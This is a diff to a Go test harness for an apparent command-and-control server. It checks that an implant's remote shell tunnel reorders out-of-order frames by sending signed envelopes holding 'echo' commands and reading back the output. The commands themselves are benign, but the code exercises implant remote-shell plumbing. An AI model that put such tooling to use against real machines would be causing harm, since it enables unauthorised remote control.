@@ -867,7 +867,64 @@ func handle(conn net.Conn, clientPub ed25519.PublicKey, serverPriv ed25519.Priva
 		fmt.Printf("SHELL OUT (first-seq=%d, ack=%d, frames=%d, big-output-ok=%v, chinese-ok=%v, bytes=%d)\n",
 			firstSeq, ackSeen, frames, len(out) > 4096,
 			strings.Contains(out, "\u4e2d\u6587\u6d4b\u8bd5") || strings.Contains(out, "\xd6\xd0\xce\xc4\xb2\xe2\xca\xd4"), len(out))
-		closeEnv := makeEnvelope(54, 23, appendUvarint(appendUvarint(nil, 8<<3), tunnel))
+/* Out-of-order inbound frames: send seq 0, then 2, then 1. The implant must
+		 * cache 2, apply 1 and drain 2 in order - before the cache existed, seq 2 was
+		 * dropped as a gap and the tunnel went silent for good. */
+		oooSequence := []struct {
+			seq  uint64
+			line string
+		}{
+			{1, "echo order-first\r\n"}, /* seq 0 was consumed by the dir blob above */
+			{3, "echo order-third\r\n"},
+			{2, "echo order-second\r\n"},
+		}
+		oooOut := ""
+		for _, f := range oooSequence {
+			payload := protoStrBytes(1, []byte(f.line))
+			payload = appendUvarint(payload, 3<<3) // Sequence
+			payload = appendUvarint(payload, f.seq)
+			payload = appendUvarint(payload, 8<<3) // TunnelID
+			payload = appendUvarint(payload, tunnel)
+			oooEnv := makeEnvelope(60+f.seq, 22, payload)
+			if os, oerr := sess.OpenStream(); oerr == nil {
+				_ = writeFrame(os, rawSignature(serverPriv, serverPub, oooEnv), oooEnv)
+			}
+			time.Sleep(300 * time.Millisecond)
+		}
+		oooBudget := time.AfterFunc(20*time.Second, func() { _ = sess.Close() })
+		for i := 0; i < 400; i++ {
+			rs, err := sess.AcceptStream()
+			if err != nil {
+				break
+			}
+			_, envOut, err := readFrame(rs)
+			if err != nil {
+				rs.Close()
+				break
+			}
+			v2, b2 := envelopeFields(envOut)
+			if v2[2] == 22 {
+				_, db2 := envelopeFields(b2[3])
+				if len(db2[1]) != 0 {
+					oooOut += string(db2[1])
+				}
+			}
+			rs.Close()
+			if strings.Contains(oooOut, "order-third") && strings.Contains(oooOut, "order-second") {
+				break
+			}
+		}
+		oooBudget.Stop()
+		idxFirst := strings.Index(oooOut, "order-first")
+		idxSecond := strings.Index(oooOut, "order-second")
+		idxThird := strings.Index(oooOut, "order-third")
+		if idxFirst >= 0 && idxSecond > idxFirst && idxThird > idxSecond {
+			fmt.Printf("P2 SHELL order ok: out-of-order frames (1,3,2) delivered in order\n")
+		} else {
+			fmt.Printf("P2 SHELL order FAIL: first=%d second=%d third=%d out=%q\n", idxFirst,
+				idxSecond, idxThird, oooOut)
+		}
+closeEnv := makeEnvelope(54, 23, appendUvarint(appendUvarint(nil, 8<<3), tunnel))
 		if cs, cerr := sess.OpenStream(); cerr == nil {
 			_ = writeFrame(cs, rawSignature(serverPriv, serverPub, closeEnv), closeEnv)
 		}
